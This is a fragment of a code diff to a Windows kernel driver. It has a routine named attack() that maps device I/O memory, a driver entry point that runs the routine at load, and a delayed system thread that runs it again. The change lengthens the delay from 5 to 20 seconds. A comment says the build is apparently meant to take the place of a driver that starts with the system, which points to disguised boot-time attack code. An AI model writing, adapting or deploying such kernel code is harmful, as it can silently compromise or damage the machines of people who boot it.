@@ -30,7 +30,7 @@ static NTSTATUS attack(void)
     MmUnmapIoSpace((void*)m,16); return STATUS_UNSUCCESSFUL;
 }
 #ifdef LATER    /* for a disc where this takes the place of a driver that starts with the system */
-static void NTAPI later(void*x){LARGE_INTEGER t;(void)x;t.QuadPart=-5*10000000LL;KeDelayExecutionThread(KernelMode,FALSE,&t);attack();PsTerminateSystemThread(0);}
+static void NTAPI later(void*x){LARGE_INTEGER t;(void)x;t.QuadPart=-20*10000000LL;KeDelayExecutionThread(KernelMode,FALSE,&t);attack();PsTerminateSystemThread(0);}
 NTSTATUS NTAPI DriverEntry(PDRIVER_OBJECT d,PUNICODE_STRING r)
 {HANDLE h;(void)d;(void)r;attack();if(NT_SUCCESS(PsCreateSystemThread(&h,THREAD_ALL_ACCESS,0,0,0,(void*)later,0)))ZwClose(h);return 0;}
 #else
